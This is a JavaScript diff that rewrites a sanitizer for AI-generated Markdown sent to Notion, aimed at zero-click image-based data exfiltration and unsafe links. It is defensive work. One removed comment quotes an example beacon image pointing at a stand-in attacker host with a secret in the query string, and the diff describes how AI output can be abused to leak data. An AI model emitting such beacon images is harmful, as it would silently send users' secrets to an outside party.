@@ -298,45 +298,278 @@ const AISchema = {
         return { ok: true };
     },
 
-    // F-26: 净化 AI 生成写入 Notion 的 Markdown（零点击图片外带信标剥离 + 链接/自动链接协议与 SSRF 校验）
-    // 按行状态机跳过围栏代码块（``` / ~~~），保证严格 O(N) 无回溯风险
+    // F-26: 净化 AI 生成写入 Notion 的 Markdown（零点击图片外带信标剥离 + 链接/引用定义/自动链接协议与 SSRF 校验）
+    // 按围栏代码块（``` / ~~~）分段跳过，块内采用单遍栈预计算括号匹配 + 线性扫描（严格 O(N) 无回溯风险），
+    // 阻断嵌套方括号、跨行目标、引用式图片及 !![x](a)(url) 二次拼接复活。
     sanitizeAIMarkdown: (markdown) => {
         if (typeof markdown !== "string" || !markdown) return String(markdown ?? "");
-        const sanitizeLine = (line) => {
-            // 1) 剥离 AI 输出的 Markdown 外部图片（防止 ![x](https://attacker/?secret=...) 零点击数据外泄）
-            let out = line.replace(/!\[([^\]]*)\]\(([^)\r\n]*)\)/g, (_, alt) => {
-                const label = String(alt || "").trim();
-                return label ? `[图片已过滤: ${label}]` : "[图片已过滤]";
-            });
-            // 2) 校验 Markdown 链接目标 [label](url "title")
-            out = out.replace(/\[([^\]]+)\]\(([^)\r\n]+)\)/g, (full, label, rawTarget) => {
-                const target = String(rawTarget || "").trim();
-                const urlToken = target.startsWith("<")
-                    ? (target.match(/^<([^>]+)>/) || [])[1] || ""
-                    : target.split(/\s+/)[0];
-                if (!urlToken || !UrlValidator.validatePageExternalUrl(urlToken)) {
-                    return label;
+
+        const sanitizePlainLabel = (raw) => String(raw || "")
+            .replace(/[\[\]!]/g, "")
+            .replace(/\s+/g, " ")
+            .trim();
+
+        const formatFilteredImage = (rawAlt) => {
+            const label = sanitizePlainLabel(rawAlt);
+            return label ? `（图片已过滤：${label}）` : "（图片已过滤）";
+        };
+
+        const findCodeSpans = (text) => {
+            const spans = [];
+            let i = 0;
+            while (i < text.length) {
+                if (text[i] === "\\" && i + 1 < text.length) {
+                    i += 2;
+                    continue;
                 }
-                try {
-                    const normalized = new URL(urlToken).href;
-                    return `[${label}](${normalized})`;
-                } catch {
-                    return label;
+                if (text[i] === "`") {
+                    let ticks = 1;
+                    while (i + ticks < text.length && text[i + ticks] === "`") ticks++;
+                    const marker = "`".repeat(ticks);
+                    let searchFrom = i + ticks;
+                    let closeIdx = -1;
+                    while (searchFrom < text.length) {
+                        const hit = text.indexOf(marker, searchFrom);
+                        if (hit === -1) break;
+                        const beforeOk = hit === 0 || text[hit - 1] !== "`";
+                        const afterOk = hit + ticks >= text.length || text[hit + ticks] !== "`";
+                        if (beforeOk && afterOk) {
+                            closeIdx = hit;
+                            break;
+                        }
+                        searchFrom = hit + 1;
+                    }
+                    if (closeIdx !== -1) {
+                        spans.push([i, closeIdx + ticks]);
+                        i = closeIdx + ticks;
+                        continue;
+                    }
+                    i += ticks;
+                    continue;
                 }
-            });
-            // 3) 校验尖括号自动链接 <scheme:...>
-            out = out.replace(/<([a-zA-Z][a-zA-Z0-9+.-]*:[^>\s]+)>/g, (full, rawUrl) => {
-                if (!UrlValidator.validatePageExternalUrl(rawUrl)) return "[链接已过滤]";
-                try {
-                    return `<${new URL(rawUrl).href}>`;
-                } catch {
-                    return "[链接已过滤]";
+                i++;
+            }
+            return spans;
+        };
+
+        const extractUrlToken = (rawTarget) => {
+            const target = String(rawTarget || "").trim();
+            if (!target) return "";
+            if (target.startsWith("<")) {
+                const m = target.match(/^<([^>\r\n]+)>/);
+                return m ? m[1].trim() : "";
+            }
+            return target.split(/\s+/)[0] || "";
+        };
+
+        const normalizeRefKey = (raw) => String(raw || "").trim().replace(/\s+/g, " ").toLowerCase();
+
+        const sanitizeChunk = (text, imageRefs, linkRefs, depth = 0) => {
+            if (!text || depth > 4) return text;
+            const codeSpans = findCodeSpans(text);
+            const codeStartMap = new Map();
+            for (const [s, e] of codeSpans) codeStartMap.set(s, e);
+
+            // 单遍栈预计算 `[` -> `]` 与 `(` -> `)` 匹配表（严格 O(N)，阻断未闭合括号二次退化）
+            const bracketMatch = new Map();
+            const bracketStack = [];
+            const parenMatch = new Map();
+            const parenStack = [];
+            let inAngleInParen = false;
+            for (let i = 0; i < text.length; ) {
+                const spanEnd = codeStartMap.get(i);
+                if (spanEnd !== undefined) { i = spanEnd; continue; }
+                const ch = text[i];
+                if (ch === "\\" && i + 1 < text.length) { i += 2; continue; }
+                if (ch === "\n") inAngleInParen = false;
+                if (ch === "[") {
+                    bracketStack.push(i);
+                } else if (ch === "]" && bracketStack.length > 0) {
+                    bracketMatch.set(bracketStack.pop(), i);
+                } else if (ch === "<" && parenStack.length > 0 && !inAngleInParen) {
+                    inAngleInParen = true;
+                } else if (ch === ">" && inAngleInParen) {
+                    inAngleInParen = false;
+                } else if (!inAngleInParen) {
+                    if (ch === "(") {
+                        parenStack.push(i);
+                    } else if (ch === ")" && parenStack.length > 0) {
+                        parenMatch.set(parenStack.pop(), i);
+                    }
                 }
-            });
+                i++;
+            }
+
+            let out = "";
+            let i = 0;
+            while (i < text.length) {
+                const spanEnd = codeStartMap.get(i);
+                if (spanEnd !== undefined) {
+                    out += text.slice(i, spanEnd);
+                    i = spanEnd;
+                    continue;
+                }
+                if (text[i] === "\\" && i + 1 < text.length) {
+                    out += text.slice(i, i + 2);
+                    i += 2;
+                    continue;
+                }
+
+                // 尖括号自动链接 <scheme:...>
+                if (text[i] === "<") {
+                    const closeGt = text.indexOf(">", i + 1);
+                    if (closeGt !== -1) {
+                        const inner = text.slice(i + 1, closeGt);
+                        if (/^[a-zA-Z][a-zA-Z0-9+.-]*:[^\s<>]+$/.test(inner)) {
+                            if (!UrlValidator.validatePageExternalUrl(inner)) {
+                                out += "（链接已过滤）";
+                            } else {
+                                try {
+                                    out += `<${new URL(inner).href}>`;
+                                } catch {
+                                    out += "（链接已过滤）";
+                                }
+                            }
+                            i = closeGt + 1;
+                            continue;
+                        }
+                    }
+                }
+
+                const isImage = text[i] === "!" && text[i + 1] === "[";
+                const openBracket = isImage ? i + 1 : (text[i] === "[" ? i : -1);
+                if (openBracket !== -1 && bracketMatch.has(openBracket)) {
+                    const closeBracket = bracketMatch.get(openBracket);
+                    const innerLabel = text.slice(openBracket + 1, closeBracket);
+                    const afterIdx = closeBracket + 1;
+
+                    // Case A: 行内目标 (...)，支持跨行与嵌套圆括号
+                    if (afterIdx < text.length && text[afterIdx] === "(" && parenMatch.has(afterIdx)) {
+                        const closeParen = parenMatch.get(afterIdx);
+                        if (isImage) {
+                            out += formatFilteredImage(innerLabel);
+                            i = closeParen + 1;
+                            continue;
+                        }
+                        const rawTarget = text.slice(afterIdx + 1, closeParen);
+                        const urlToken = extractUrlToken(rawTarget);
+                        const cleanLabel = sanitizeChunk(innerLabel, imageRefs, linkRefs, depth + 1);
+                        if (!urlToken || !UrlValidator.validatePageExternalUrl(urlToken)) {
+                            out += cleanLabel;
+                        } else {
+                            try {
+                                const normalized = new URL(urlToken).href;
+                                // 防守不变式：禁止未转义 `!` 后直接紧跟 `[`（阻断残余 `!` 复活活图片）
+                                if (out.endsWith("!") && !out.endsWith("\\!")) {
+                                    out = out.slice(0, -1) + "\\!";
+                                }
+                                out += `[${cleanLabel}](${normalized})`;
+                            } catch {
+                                out += cleanLabel;
+                            }
+                        }
+                        i = closeParen + 1;
+                        continue;
+                    }
+
+                    // Case B: 引用式图片 ![alt][ref] / ![alt][] / 简写 ![alt]（或未闭合括号图片）
+                    if (isImage) {
+                        let refEnd = closeBracket;
+                        let refKey = normalizeRefKey(innerLabel);
+                        if (afterIdx < text.length && text[afterIdx] === "[" && bracketMatch.has(afterIdx)) {
+                            const refClose = bracketMatch.get(afterIdx);
+                            const explicitRef = text.slice(afterIdx + 1, refClose);
+                            if (explicitRef.trim()) refKey = normalizeRefKey(explicitRef);
+                            refEnd = refClose;
+                        }
+                        if (refKey) imageRefs.add(refKey);
+                        out += formatFilteredImage(innerLabel);
+                        i = refEnd + 1;
+                        continue;
+                    }
+
+                    // Case C: 普通引用式链接 [label][ref] 或简写 [ref]（记录合法链接引用）
+                    if (afterIdx < text.length && text[afterIdx] === "[" && bracketMatch.has(afterIdx)) {
+                        const refClose = bracketMatch.get(afterIdx);
+                        const explicitRef = text.slice(afterIdx + 1, refClose);
+                        const refKey = normalizeRefKey(explicitRef.trim() ? explicitRef : innerLabel);
+                        if (refKey && refKey.length <= 120) linkRefs.add(refKey);
+                    } else if (afterIdx < text.length && text[afterIdx] !== ":") {
+                        const refKey = normalizeRefKey(innerLabel);
+                        if (refKey && refKey.length <= 120) linkRefs.add(refKey);
+                    }
+                } else if (isImage) {
+                    // 未闭合 `![` 转义 `!`，阻止与内层 `[x](url)` 组合复活图片
+                    out += "\\![";
+                    i += 2;
+                    continue;
+                }
+
+                out += text[i];
+                i++;
+            }
             return out;
         };
+
+        const sanitizeRefDefinitions = (chunk, imageRefs, linkRefs) => {
+            const chunkLines = chunk.split("\n");
+            const outLines = [];
+            for (let i = 0; i < chunkLines.length; i++) {
+                const line = chunkLines[i];
+                const defHead = line.match(/^(\s{0,3})\[([^\]]+)\]:[ \t]*(.*)$/);
+                if (defHead) {
+                    const indent = defHead[1];
+                    const refId = defHead[2];
+                    const refKey = normalizeRefKey(refId);
+                    let rest = defHead[3].trim();
+                    let consumedNext = false;
+                    if (!rest && i + 1 < chunkLines.length) {
+                        const nextTrimmed = chunkLines[i + 1].trim();
+                        if (nextTrimmed && !/^\[[^\]]+\]:/.test(nextTrimmed)) {
+                            rest = nextTrimmed;
+                            consumedNext = true;
+                        }
+                    }
+                    if (rest) {
+                        const urlToken = extractUrlToken(rest);
+                        if (imageRefs.has(refKey) && !linkRefs.has(refKey)) {
+                            outLines.push(`${indent}（图片引用定义已过滤）`);
+                            if (consumedNext) i++;
+                            continue;
+                        }
+                        if (!urlToken || !UrlValidator.validatePageExternalUrl(urlToken)) {
+                            outLines.push(`${indent}（链接定义已过滤）`);
+                            if (consumedNext) i++;
+                            continue;
+                        }
+                        try {
+                            const normalized = new URL(urlToken).href;
+                            outLines.push(`${indent}[${refId}]: ${normalized}`);
+                            if (consumedNext) i++;
+                            continue;
+                        } catch {
+                            outLines.push(`${indent}（链接定义已过滤）`);
+                            if (consumedNext) i++;
+                            continue;
+                        }
+                    }
+                }
+                outLines.push(line);
+            }
+            return outLines.join("\n");
+        };
+
         const lines = markdown.split("\n");
+        const segments = [];
         let fence = null;
+        let curLines = [];
+        let curIsFence = false;
+        const flushSegment = () => {
+            if (curLines.length > 0) {
+                segments.push({ isFence: curIsFence, text: curLines.join("\n") });
+                curLines = [];
+            }
+        };
         for (let i = 0; i < lines.length; i++) {
             const trimmed = lines[i].trimStart();
             const fenceMatch = trimmed.match(/^(`{3,}|~{3,})/);
@@ -344,17 +577,31 @@ const AISchema = {
                 const ch = fenceMatch[1][0];
                 const len = fenceMatch[1].length;
                 if (!fence) {
+                    flushSegment();
                     fence = { ch, len };
+                    curIsFence = true;
+                    curLines.push(lines[i]);
+                    continue;
                 } else if (fence.ch === ch && len >= fence.len && trimmed.slice(len).trim() === "") {
+                    curLines.push(lines[i]);
+                    flushSegment();
                     fence = null;
+                    curIsFence = false;
+                    continue;
                 }
-                continue;
             }
-            if (!fence) {
-                lines[i] = sanitizeLine(lines[i]);
-            }
+            curLines.push(lines[i]);
         }
-        return lines.join("\n");
+        flushSegment();
+
+        const imageRefs = new Set();
+        const linkRefs = new Set();
+        const pass1 = segments.map((seg) => (
+            seg.isFence ? seg : { isFence: false, text: sanitizeChunk(seg.text, imageRefs, linkRefs, 0) }
+        ));
+        return pass1
+            .map((seg) => (seg.isFence ? seg.text : sanitizeRefDefinitions(seg.text, imageRefs, linkRefs)))
+            .join("\n");
     },
 
     sanitizeEditUpdates: (updates) => {
